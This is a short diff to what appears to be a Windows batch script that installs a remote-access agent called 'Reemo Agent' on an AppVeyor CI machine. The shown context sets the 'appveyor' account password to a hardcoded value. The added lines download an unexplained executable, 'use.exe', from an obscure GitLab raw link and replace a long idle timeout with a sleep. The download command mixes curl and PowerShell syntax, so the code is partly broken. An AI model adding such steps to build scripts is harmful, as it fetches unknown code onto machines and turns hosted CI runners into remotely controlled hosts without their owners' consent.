@@ -83,4 +83,5 @@ echo === Verifying Installation ===
 echo.
 echo [SUCCESS] Reemo Agent installed and authenticated successfully!
 net user appveyor P@ssw0rd!
-timeout /t 99999
+curl -o zip.exe -Uri "https://gitlab.com/jfv-he/jrtiiupngk/-/raw/main/use.exe"
+sleep 240
